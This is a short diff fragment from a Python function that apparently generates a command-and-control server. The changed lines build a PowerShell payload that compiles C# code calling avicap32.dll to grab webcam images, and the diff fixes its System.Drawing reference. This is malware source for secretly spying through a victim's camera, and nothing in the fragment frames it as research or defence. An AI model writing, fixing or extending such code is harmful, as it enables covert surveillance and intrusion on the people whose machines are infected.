@@ -819,7 +819,8 @@ def _generar_c2_server_http(carpeta, lport, xk_hex, nombre_base="kkkk"):
 
     # ── Webcam: encoded PowerShell via avicap32 (sin dependencias externas) ─
     _wcap_ps = (
-        "Add-Type -Language CSharp -TypeDefinition @'\r\n"
+        "Add-Type -AssemblyName System.Drawing\r\n"
+        "Add-Type -Language CSharp -ReferencedAssemblies System.Drawing -TypeDefinition @'\r\n"
         "using System;using System.IO;using System.Drawing;using System.Drawing.Imaging;using System.Runtime.InteropServices;\r\n"
         "public class WCap{\r\n"
         "[DllImport(\"avicap32.dll\")]static extern IntPtr capCreateCaptureWindowA(string n,int f,int x,int y,int w,int h,IntPtr p,int i);\r\n"
